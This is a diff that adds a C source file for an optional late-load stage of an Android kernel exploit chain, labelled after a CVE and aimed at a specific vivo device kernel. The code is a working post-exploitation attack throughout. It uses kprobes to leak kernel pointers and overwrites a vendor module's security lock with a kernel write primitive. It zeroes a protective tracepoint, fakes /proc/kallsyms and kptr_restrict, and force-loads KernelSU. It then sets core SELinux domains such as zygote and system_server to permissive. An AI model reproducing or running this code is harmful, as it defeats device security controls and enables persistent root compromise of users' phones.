@@ -1,0 +1,779 @@
+/*
+ * Optional KernelSU late-load stage for CVE-2026-143204.
+ *
+ * This is deliberately separate from the credential-escalation chain: the
+ * caller already has uid/euid 0, full capabilities and SELinux permissive.
+ * If the optional stage fails, the caller still falls back to the root shell.
+ *
+ * Target-specific facts (all verified against the 6.12.81 g84df9a image and
+ * the working 99235/99490 PD2505 notes):
+ *   - hooks_defend is a permanent vendor module that guards module loading.
+ *   - The effective gate for this kernel is the one-shot
+ *     /sys/kernel/bsp_security/unlocked lock:
+ *         hooks_defend .data + 0xb28 + 0x20
+ *     Clearing it and writing "1" through sysfs unlocks module loading.
+ *   - Do NOT clear module_notify_list+0x40 on this kernel: 99235 notes show
+ *     it causes an immediate panic.  PHLE/NHLE writes are intentionally not
+ *     performed here.
+ *   - vivo's vr module registers a sys_exit tracepoint that kills euid-0
+ *     tasks originating from the app/shell context.  Neutralise it by writing
+ *     __tracepoint_sys_exit.funcs (offset +0x48) to zero before late-load.
+ *   - manager discovery, ksud path selection, private /proc/kallsyms view and
+ *     ksud late-load follow the working CVE-2026-99490 PD2505 implementation.
+ */
+#ifndef UAR_LATELOAD_INC
+#define UAR_LATELOAD_INC
+
+#include <dirent.h>
+
+#define LATE_KSYMS_RAW         "/data/local/tmp/ksyms_raw.txt"
+#define LATE_KSYMS_RAW_ALT     "/data/local/tmp/ksyms.txt"
+#define LATE_KSYMS_LIVE        "/data/local/tmp/ksyms_live.txt"
+#define LATE_KPTR_DUMMY        "/data/local/tmp/kptr_dummy"
+#define LATE_POLICY_SCRIPT     "/data/local/tmp/uar143204_policy.sh"
+#define LATE_ARM64_SYS_UNSHARE 97L
+#define LATE_ARM64_SYS_MOUNT   40L
+#define LATE_MS_BIND_          0x1000UL
+#define LATE_MS_PRIVATE_REC_   (0x4000UL | 0x40000UL)
+
+/* hooks_defend / kernel module layout constants for this target. */
+#define LATE_HOOKS_MODNAME          "hooks_defend"
+#define LATE_HOOKS_KOBJ_TO_DATA     0x1068ULL
+#define LATE_HOOKS_UNLOCKED_LOCK_OFF 0xb48ULL  /* .data+0xb28 attr, +0x20 lock */
+#define LATE_MODULE_MEM_DATA_OFF    0x208ULL   /* struct module.mem[1].base */
+
+static char g_late_mgr[128];
+static char g_late_ksud[768];
+
+static int late_valid_pkg(const char *s)
+{
+    if (!s || !*s || strlen(s) >= 120)
+        return 0;
+    for (; *s; s++) {
+        if (!((*s >= 'a' && *s <= 'z') || (*s >= 'A' && *s <= 'Z') ||
+              (*s >= '0' && *s <= '9') || *s == '.' || *s == '_'))
+            return 0;
+    }
+    return 1;
+}
+
+static int late_shell_first_line(const char *cmd, char *out, size_t cap)
+{
+    FILE *pp = popen(cmd, "r");
+    char line[512];
+
+    if (!pp)
+        return -1;
+    if (!fgets(line, sizeof(line), pp)) {
+        pclose(pp);
+        return -1;
+    }
+    pclose(pp);
+    while (*line == ' ' || *line == '\t')
+        memmove(line, line + 1, strlen(line));
+    {
+        size_t n = strlen(line);
+        while (n && (line[n - 1] == '\n' || line[n - 1] == '\r' ||
+                     line[n - 1] == ' ' || line[n - 1] == '\t'))
+            line[--n] = 0;
+    }
+    if (!line[0] || strlen(line) + 1 > cap)
+        return -1;
+    strcpy(out, line);
+    return 0;
+}
+
+static int late_ksud_lib_has_uapi(const char *path)
+{
+    FILE *f = fopen(path, "rb");
+    long size;
+    char *buf;
+    int found = 0;
+
+    if (!f)
+        return 0;
+    if (fseek(f, 0, SEEK_END) != 0) {
+        fclose(f);
+        return 0;
+    }
+    size = ftell(f);
+    if (size < (1L << 20) || size > (128L << 20)) {
+        fclose(f);
+        return 0;
+    }
+    rewind(f);
+    buf = malloc((size_t)size);
+    if (buf && fread(buf, 1, (size_t)size, f) == (size_t)size)
+        found = memmem(buf, (size_t)size, "uapi", 4) != NULL;
+    free(buf);
+    fclose(f);
+    return found;
+}
+
+/*
+ * Discover a KSU-family manager and its in-place ksud library while we still
+ * have the launch identity.  The list and the "uapi" fingerprint match the
+ * working 99490 PD2505 implementation.
+ */
+static int resolve_manager(void)
+{
+    static const char *const managers[] = {
+        "me.weishu.kernelsu",
+        "com.sukisu.ultra",
+        "com.sukisu.nova",
+        "com.rifsxd.ksunext",
+        "com.resukisu.resukisu",
+        "me.yuki.fina",
+        "org.rouyashiki.yukisu",
+    };
+    const char *env = getenv("UAR_MANAGER");
+    char chosen[128] = {0};
+    char cmd[512], line[512], apk[448], libdir[512];
+    unsigned int i;
+
+    if (env && *env) {
+        if (!late_valid_pkg(env)) {
+            sb_log("[*] UAR_MANAGER has invalid package name\n");
+        } else {
+            snprintf(cmd, sizeof(cmd), "pm path %s 2>/dev/null | head -1", env);
+            if (late_shell_first_line(cmd, line, sizeof(line)) == 0 &&
+                !strncmp(line, "package:", 8))
+                snprintf(chosen, sizeof(chosen), "%s", env);
+        }
+    }
+    if (!chosen[0]) {
+        for (i = 0; i < sizeof(managers) / sizeof(managers[0]); i++) {
+            snprintf(cmd, sizeof(cmd), "pm path %s 2>/dev/null | head -1",
+                     managers[i]);
+            if (late_shell_first_line(cmd, line, sizeof(line)) == 0 &&
+                !strncmp(line, "package:", 8)) {
+                snprintf(chosen, sizeof(chosen), "%s", managers[i]);
+                break;
+            }
+        }
+    }
+    if (!chosen[0]) {
+        sb_log("[*] no installed KSU-family manager found\n");
+        return -1;
+    }
+    snprintf(g_late_mgr, sizeof(g_late_mgr), "%s", chosen);
+    snprintf(cmd, sizeof(cmd),
+             "pm path %s 2>/dev/null | head -1 | cut -d: -f2", chosen);
+    if (late_shell_first_line(cmd, apk, sizeof(apk)) != 0) {
+        sb_log("[*] manager %s has no APK path\n", chosen);
+        return -1;
+    }
+    {
+        char *slash = strrchr(apk, '/');
+
+        if (!slash)
+            return -1;
+        *slash = 0;
+        snprintf(libdir, sizeof(libdir), "%s/lib/arm64", apk);
+    }
+    g_late_ksud[0] = 0;
+    {
+        DIR *dir = opendir(libdir);
+        struct dirent *de;
+
+        if (dir) {
+            while ((de = readdir(dir)) != NULL) {
+                char path[600];
+                size_t nl = strlen(de->d_name);
+
+                if (nl < 4 || strcmp(de->d_name + nl - 3, ".so"))
+                    continue;
+                snprintf(path, sizeof(path), "%s/%s", libdir, de->d_name);
+                if (late_ksud_lib_has_uapi(path)) {
+                    snprintf(g_late_ksud, sizeof(g_late_ksud), "%s", path);
+                    break;
+                }
+            }
+            closedir(dir);
+        }
+    }
+    if (!g_late_ksud[0]) {
+        char fallback[600];
+
+        snprintf(fallback, sizeof(fallback), "%s/libksud.so", libdir);
+        if (late_ksud_lib_has_uapi(fallback))
+            snprintf(g_late_ksud, sizeof(g_late_ksud), "%s", fallback);
+    }
+    if (!g_late_ksud[0]) {
+        sb_log("[*] manager %s: no ksud library with uapi marker in %s\n",
+               chosen, libdir);
+        return -1;
+    }
+    sb_log("[*] late manager=%s ksud=%s\n", g_late_mgr, g_late_ksud);
+    return 0;
+}
+
+static int late_module_live(void)
+{
+    FILE *f = fopen("/proc/modules", "r");
+    char line[512];
+    int live = 0;
+
+    if (!f)
+        return 0;
+    while (fgets(line, sizeof(line), f)) {
+        if (!strncmp(line, "kernelsu ", 9) && strstr(line, " Live")) {
+            live = 1;
+            break;
+        }
+    }
+    fclose(f);
+    return live;
+}
+
+/* Convert our 3-column ksyms.txt (addr type name) or upstream 2-column
+ * ksyms (addr name) into a live /proc/kallsyms-format file for this boot. */
+static int late_build_live_kallsyms(uint64_t slide)
+{
+    const char *raw = access(LATE_KSYMS_RAW, R_OK) == 0 ?
+                      LATE_KSYMS_RAW : LATE_KSYMS_RAW_ALT;
+    FILE *in = fopen(raw, "r");
+    FILE *out;
+    char line[512];
+    unsigned long long added = 0;
+
+    if (!in) {
+        sb_log("[*] late ksyms raw missing (%s / %s)\n",
+               LATE_KSYMS_RAW, LATE_KSYMS_RAW_ALT);
+        return -1;
+    }
+    out = fopen(LATE_KSYMS_LIVE, "w");
+    if (!out) {
+        fclose(in);
+        sb_log("[*] late ksyms live open failed errno=%d\n", errno);
+        return -1;
+    }
+    while (fgets(line, sizeof(line), in)) {
+        char *p = line, *end, *name;
+        unsigned long long addr;
+        size_t n;
+        char type = 'T';
+
+        while (*p == ' ' || *p == '\t')
+            p++;
+        addr = strtoull(p, &end, 16);
+        if (end == p)
+            continue;
+        p = end;
+        while (*p == ' ' || *p == '\t')
+            p++;
+        /* Optional one-letter symbol type followed by whitespace. */
+        if (((*p >= 'A' && *p <= 'Z') || (*p >= 'a' && *p <= 'z')) &&
+            (p[1] == ' ' || p[1] == '\t')) {
+            type = *p;
+            p += 2;
+            while (*p == ' ' || *p == '\t')
+                p++;
+        }
+        name = p;
+        n = strlen(name);
+        while (n && (name[n - 1] == '\n' || name[n - 1] == '\r' ||
+                     name[n - 1] == ' ' || name[n - 1] == '\t'))
+            name[--n] = 0;
+        if (!*name)
+            continue;
+        fprintf(out, "%016llx %c %s\n", addr + slide, type, name);
+        added++;
+    }
+    fflush(out);
+    fsync(fileno(out));
+    fclose(out);
+    fclose(in);
+    chmod(LATE_KSYMS_LIVE, 0644);
+    sb_log("[*] late ksyms live written n=%llu raw=%s\n", added, raw);
+    return added > 100000ULL ? 0 : -1;
+}
+
+static int late_setup_view_ns(void)
+{
+    long rc;
+    int fd;
+
+    rc = syscall(LATE_ARM64_SYS_UNSHARE, 0x20000L); /* CLONE_NEWNS */
+    if (rc != 0) {
+        sb_log("[*] late unshare failed rc=%ld errno=%d\n", rc, errno);
+        return -1;
+    }
+    rc = syscall(LATE_ARM64_SYS_MOUNT, 0L, (long)"/", 0L,
+                 (long)LATE_MS_PRIVATE_REC_, 0L);
+    if (rc != 0) {
+        sb_log("[*] late mount private failed rc=%ld errno=%d\n", rc, errno);
+        return -1;
+    }
+    rc = syscall(LATE_ARM64_SYS_MOUNT, (long)LATE_KSYMS_LIVE,
+                 (long)"/proc/kallsyms", 0L, (long)LATE_MS_BIND_, 0L);
+    if (rc != 0) {
+        sb_log("[*] late bind kallsyms failed rc=%ld errno=%d\n", rc, errno);
+        return -1;
+    }
+    {
+        int tfd = open(LATE_KPTR_DUMMY, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+
+        if (tfd >= 0) {
+            (void)!write(tfd, "2", 1);
+            close(tfd);
+        }
+    }
+    rc = syscall(LATE_ARM64_SYS_MOUNT, (long)LATE_KPTR_DUMMY,
+                 (long)"/proc/sys/kernel/kptr_restrict", 0L,
+                 (long)LATE_MS_BIND_, 0L);
+    if (rc != 0) {
+        sb_log("[*] late bind kptr dummy failed rc=%ld errno=%d\n", rc, errno);
+        return -1;
+    }
+    fd = open("/proc/kallsyms", O_RDONLY);
+    if (fd >= 0) {
+        char b[128];
+        ssize_t n = read(fd, b, sizeof(b) - 1);
+
+        close(fd);
+        if (n > 0) {
+            char *nl;
+
+            b[n] = 0;
+            nl = strchr(b, '\n');
+            if (nl)
+                *nl = 0;
+            sb_log("[*] late kallsyms probe: %s\n", b);
+        }
+    } else {
+        sb_log("[*] late kallsyms open failed errno=%d\n", errno);
+        return -1;
+    }
+    return 0;
+}
+
+/*
+ * Fetch hooks_defend's module kobject with a single module_sect_read kprobe.
+ * Reading any exposed section file triggers it; .data is tried first because
+ * some builds expose it, then __jump_table (which 99235 notes is always
+ * exposed on this PD2505 kernel).
+ */
+static int late_hooks_kobj(uint64_t *kobj_out)
+{
+    static const char *const sections[] = {
+        "/sys/module/hooks_defend/sections/.data",
+        "/sys/module/hooks_defend/sections/__jump_table",
+        "/sys/module/hooks_defend/sections/.text",
+        "/sys/module/hooks_defend/sections/.bss",
+    };
+    char filt[64];
+    uint64_t kobj = 0;
+    int attempt;
+
+    tf_write("kprobe_events", "-:kprobes/g99490\n");
+    tf_write("kprobe_events", "-:g99490\n");
+    if (tf_write("kprobe_events",
+                 "p:g99490 module_sect_read kobj=$arg2:x64\n") != 0) {
+        sb_log("[*] late gateleak probe write failed errno=%d\n", errno);
+        return -1;
+    }
+    snprintf(filt, sizeof(filt), "common_pid == %d\n", (int)getpid());
+    tf_write("events/kprobes/g99490/filter", filt);
+    tf_write("events/kprobes/g99490/enable", "1\n");
+    tf_trunc("trace");
+    tf_write("tracing_on", "1\n");
+    for (attempt = 0; attempt < 8 && !kobj; attempt++) {
+        char *buf;
+        unsigned int i;
+
+        for (i = 0; i < sizeof(sections) / sizeof(sections[0]); i++) {
+            int fd = open(sections[i], O_RDONLY);
+
+            if (fd >= 0) {
+                char b[64];
+                ssize_t n = read(fd, b, sizeof(b));
+
+                (void)n;
+                close(fd);
+            }
+        }
+        usleep(12000);
+        tf_write("tracing_on", "0\n");
+        buf = tf_read_all("trace", NULL);
+        if (buf) {
+            char *line = buf;
+
+            while ((line = strstr(line, "g99490")) != NULL) {
+                char *beg = line;
+
+                while (beg > buf && beg[-1] != '\n')
+                    beg--;
+                kobj = trace_hex(beg, "kobj=");
+                if (kobj)
+                    break;
+                line = strchr(line, '\n');
+                if (!line)
+                    break;
+                line++;
+            }
+            free(buf);
+        }
+        if (!kobj)
+            tf_write("tracing_on", "1\n");
+    }
+    tf_write("tracing_on", "0\n");
+    tf_write("events/kprobes/g99490/enable", "0\n");
+    tf_write("kprobe_events", "-:g99490\n");
+    if (!kobj)
+        return -1;
+    *kobj_out = kobj;
+    return 0;
+}
+
+/*
+ * Fallback for a kernel where the section sysfs trigger is unavailable:
+ * walk the global module list with the arbitrary-read kprobe and locate the
+ * module named hooks_defend, then read module.mem[MOD_DATA].base.
+ * The target's `modules` link symbol is 0x10 bytes before
+ * module_notify_list (verified in verify_profile.py).
+ */
+static int late_hooks_data_from_modules(uint64_t slide, uint64_t *data_out)
+{
+    uint64_t head = g_prof.sym_module_notify_list + slide - 0x10ULL;
+    uint64_t next = 0;
+    unsigned int i;
+
+    if (kread_addrs(&head, 1, &next) != 0 || !next)
+        return -1;
+    for (i = 0; i < 512U; i++) {
+        uint64_t mod, addrs[8], vals[8];
+        char name[49];
+        unsigned int j;
+
+        if (next == head)
+            break;
+        if ((next >> 48) != 0xffffULL)
+            return -1;
+        mod = next - 8ULL;
+        for (j = 0; j < 8U; j++)
+            addrs[j] = mod + 0x08ULL + 8ULL * j;
+        if (kread_addrs(addrs, 8, vals) != 0)
+            return -1;
+        memcpy(name, &vals[2], 48);
+        name[48] = 0;
+        if (!strcmp(name, LATE_HOOKS_MODNAME)) {
+            uint64_t mem = mod + LATE_MODULE_MEM_DATA_OFF;
+            uint64_t data = 0;
+
+            if (kread_addrs(&mem, 1, &data) != 0 || !data)
+                return -1;
+            sb_log("[*] hooks_defend module=%#" PRIx64 " data=%#" PRIx64
+                   " (mod-0x1000=%#" PRIx64 ")\n", mod, data,
+                   mod - 0x1000ULL);
+            *data_out = data;
+            return 0;
+        }
+        next = vals[0];
+    }
+    return -1;
+}
+
+static int late_read_u32(uint64_t addr, uint32_t *value)
+{
+    uint64_t v = 0;
+
+    if (kread_addrs(&addr, 1, &v) != 0)
+        return -1;
+    *value = (uint32_t)v;
+    return 0;
+}
+
+static int late_write_file(const char *path, const char *text)
+{
+    int fd = open(path, O_WRONLY | O_CLOEXEC);
+    size_t len = strlen(text);
+    ssize_t n;
+
+    if (fd < 0)
+        return -errno;
+    n = write(fd, text, len);
+    close(fd);
+    return n == (ssize_t)len ? 0 : -EIO;
+}
+
+static int late_read_small_file(const char *path, char *buf, size_t cap)
+{
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    ssize_t n;
+
+    if (fd < 0)
+        return -errno;
+    n = read(fd, buf, cap - 1);
+    close(fd);
+    if (n <= 0)
+        return -EIO;
+    buf[n] = 0;
+    return 0;
+}
+
+static int late_unlock_hooks_defend(uint64_t data, uint64_t slide,
+                                    const struct sock_filter *filter,
+                                    const int cpus[RECLAIM_CPU_COUNT])
+{
+    uint64_t lock_addr = data + LATE_HOOKS_UNLOCKED_LOCK_OFF;
+    uint32_t lock = 0;
+    char rb[16];
+    int err;
+
+    if ((data >> 48) != 0xffffULL || (data & 0x7U) != 0) {
+        sb_log("[*] late hooks_defend data pointer invalid: %#" PRIx64 "\n",
+               data);
+        return -1;
+    }
+    if (late_read_u32(lock_addr, &lock) != 0) {
+        sb_log("[*] late unlocked.lock kread failed\n");
+        return -1;
+    }
+    sb_log("[*] hooks_defend data=%#" PRIx64 " unlocked.lock@%#" PRIx64
+           "=%#x\n", data, lock_addr, lock);
+    if (lock != 0U &&
+        !do_stage_b_write(slide, lock_addr, lock,
+                          "hooks_defend.unlocked.lock", filter, cpus)) {
+        sb_log("[*] late unlocked.lock write failed\n");
+        return -1;
+    }
+    err = late_write_file("/sys/kernel/bsp_security/unlocked", "1\n");
+    if (err != 0) {
+        sb_log("[*] late unlocked sysfs write failed err=%d\n", -err);
+        return -1;
+    }
+    if (late_read_small_file("/sys/kernel/bsp_security/unlocked", rb,
+                             sizeof(rb)) != 0 || rb[0] != '1') {
+        sb_log("[*] late unlocked sysfs verify failed\n");
+        return -1;
+    }
+    sb_log("[+] vivo hooks_defend unlocked\n");
+    return 0;
+}
+
+static int late_zero_sys_exit_funcs(uint64_t slide,
+                                    const struct sock_filter *filter,
+                                    const int cpus[RECLAIM_CPU_COUNT])
+{
+    uint64_t addr = g_prof.sym_tracepoint_sys_exit + slide +
+                    g_prof.tracepoint_funcs_off;
+    uint64_t val = 0;
+    uint32_t lo, hi;
+
+    if (kread_addrs(&addr, 1, &val) != 0) {
+        sb_log("[*] late sys_exit.funcs kread failed\n");
+        return -1;
+    }
+    if (val == 0ULL) {
+        sb_log("[*] late sys_exit.funcs already zero\n");
+        return 0;
+    }
+    lo = (uint32_t)val;
+    hi = (uint32_t)(val >> 32);
+    sb_log("[*] late sys_exit.funcs@%#" PRIx64 "=%#" PRIx64 "\n", addr, val);
+    if (lo != 0U &&
+        !do_stage_b_write(slide, addr, lo, "sys_exit.funcs.lo", filter,
+                          cpus)) {
+        sb_log("[*] late sys_exit.funcs.lo write failed\n");
+        return -1;
+    }
+    if (hi != 0U &&
+        !do_stage_b_write(slide, addr + 4U, hi, "sys_exit.funcs.hi", filter,
+                          cpus)) {
+        sb_log("[*] late sys_exit.funcs.hi write failed\n");
+        return -1;
+    }
+    val = 0;
+    if (kread_addrs(&addr, 1, &val) != 0 || val != 0ULL) {
+        sb_log("[*] late sys_exit.funcs verify failed val=%#" PRIx64 "\n", val);
+        return -1;
+    }
+    sb_log("[+] vivo vr sys_exit probe neutralised\n");
+    return 0;
+}
+
+static int late_ksu_late_load(void)
+{
+    int variant;
+
+    if (late_module_live()) {
+        sb_log("[*] kernelsu already Live; skip late-load\n");
+        return 1;
+    }
+    for (variant = 0; variant < 2; variant++) {
+        pid_t pid = fork();
+        int st = 0, done = 0, t;
+
+        if (pid == 0) {
+            if (variant == 0)
+                execl(g_late_ksud, g_late_ksud, "late-load", "--allow-shell",
+                      "--package-name", g_late_mgr, (char *)NULL);
+            else
+                execl(g_late_ksud, g_late_ksud, "late-load", (char *)NULL);
+            _exit(127);
+        }
+        if (pid < 0) {
+            sb_log("[*] late ksud fork failed errno=%d\n", errno);
+            return 0;
+        }
+        sb_log("[*] late ksud v%d start pid=%d pkg=%s\n", variant, (int)pid,
+               g_late_mgr);
+        for (t = 0; t < 200; t++) {
+            pid_t w = waitpid(pid, &st, WNOHANG);
+
+            if (w == pid) {
+                done = 1;
+                break;
+            }
+            if (w < 0)
+                break;
+            if (late_module_live())
+                break;
+            usleep(100000);
+        }
+        sb_log("[*] late ksud v%d done=%d rc=%d live=%d\n", variant, done,
+               done && WIFEXITED(st) ? WEXITSTATUS(st) : -1,
+               late_module_live());
+        for (t = 0; t < 30; t++) {
+            if (late_module_live())
+                return 1;
+            usleep(100000);
+        }
+        if (!done)
+            break;
+    }
+    return late_module_live();
+}
+
+/*
+ * Apply the 99490/99235 SELinux allow set after the KSU policy reload.
+ * The script is piped through ksud's own debug-su path; do not restore
+ * enforcing here because the root-shell fallback still needs the permissive
+ * window of this boot.
+ */
+static void late_apply_policy_patch(void)
+{
+    FILE *f;
+    char cmd[2048];
+    int rc;
+
+    f = fopen(LATE_POLICY_SCRIPT, "w");
+    if (!f) {
+        sb_log("[*] late policy script open failed errno=%d\n", errno);
+        return;
+    }
+    {
+        static const char *const rules[] = {
+            "allow domain unlabeled packet send",
+            "allow domain unlabeled packet recv",
+            "allow kernel unlabeled packet send",
+            "allow kernel unlabeled packet recv",
+        };
+        static const char *const permissive[] = {
+            "hal_audio_default",
+            "hal_camera_default",
+            "vivocameraserver",
+            "hal_sensorfactory_default",
+            "vendor_hal_poweroptservice_qti",
+            "vendor_shsusrd",
+            "zygote",
+            "system_server",
+            "netd",
+            "logd",
+            "hal_health_default",
+        };
+        unsigned int i;
+
+        for (i = 0; i < sizeof(rules) / sizeof(rules[0]); i++)
+            fprintf(f, "'%s' sepolicy patch '%s'\n", g_late_ksud, rules[i]);
+        for (i = 0; i < sizeof(permissive) / sizeof(permissive[0]); i++)
+            fprintf(f, "'%s' sepolicy patch 'permissive %s'\n",
+                    g_late_ksud, permissive[i]);
+        fprintf(f, "for D in $(dmesg 2>/dev/null | sed -n "
+                "'s/.*scontext=u:r:\\([a-z_0-9]*\\):s0.*permissive=0.*/\\1/p' "
+                "| sort -u); do case \"$D\" in kernel|shell|init|ueventd) "
+                "continue;; esac; '%s' sepolicy patch \"permissive $D\"; "
+                "done\ntrue\n", g_late_ksud);
+    }
+    fflush(f);
+    fsync(fileno(f));
+    fclose(f);
+    chmod(LATE_POLICY_SCRIPT, 0644);
+
+    snprintf(cmd, sizeof(cmd), "'%s' debug su < '%s' 2>&1",
+             g_late_ksud, LATE_POLICY_SCRIPT);
+    {
+        FILE *pp = popen(cmd, "r");
+        char line[512];
+
+        if (!pp) {
+            sb_log("[*] late policy patch popen failed errno=%d\n", errno);
+            return;
+        }
+        while (fgets(line, sizeof(line), pp)) {
+            size_t n = strlen(line);
+
+            while (n && (line[n - 1] == '\n' || line[n - 1] == '\r'))
+                line[--n] = 0;
+            if (*line)
+                sb_log("  policy| %s\n", line);
+        }
+        rc = pclose(pp);
+        sb_log("[*] late policy patch rc=%d\n", rc);
+    }
+}
+
+/*
+ * Complete optional late-load flow.  Returns 0 only when kernelsu is Live.
+ * It never halts the caller: a failed attempt falls back to the root shell.
+ */
+static int late_load_attempt(uint64_t slide, const struct sock_filter *filter,
+                             const int cpus[RECLAIM_CPU_COUNT])
+{
+    uint64_t kobj = 0, data = 0;
+    int live;
+
+    if (!g_late_ksud[0]) {
+        sb_log("[*] late-load skipped: no manager/ksud\n");
+        return -1;
+    }
+    if (late_module_live()) {
+        sb_log("[*] late-load skipped: kernelsu already Live\n");
+        return 0;
+    }
+    if (access("/sys/module/hooks_defend", F_OK) == 0) {
+        if (late_hooks_kobj(&kobj) == 0 && kobj != 0) {
+            data = kobj - LATE_HOOKS_KOBJ_TO_DATA;
+            sb_log("[*] hooks_defend kobj=%#" PRIx64 " data=%#" PRIx64 "\n",
+                   kobj, data);
+        } else if (late_hooks_data_from_modules(slide, &data) == 0) {
+            sb_log("[*] hooks_defend data from modules list=%#" PRIx64 "\n",
+                   data);
+        } else {
+            sb_log("[*] late-load aborted: hooks_defend data not found\n");
+            return -1;
+        }
+        if (late_unlock_hooks_defend(data, slide, filter, cpus) != 0)
+            return -1;
+    } else {
+        sb_log("[*] hooks_defend absent; module gate unlock skipped\n");
+    }
+    if (late_zero_sys_exit_funcs(slide, filter, cpus) != 0)
+        return -1;
+    if (late_build_live_kallsyms(slide) != 0)
+        return -1;
+    if (late_setup_view_ns() != 0)
+        return -1;
+    live = late_ksu_late_load();
+    if (!live) {
+        sb_log("[*] late-load failed: kernelsu not Live\n");
+        return -1;
+    }
+    usleep(200000);
+    late_apply_policy_patch();
+    sb_log("[+] late-load done: kernelsu Live manager=%s\n", g_late_mgr);
+    return 0;
+}
+
+#endif /* UAR_LATELOAD_INC */
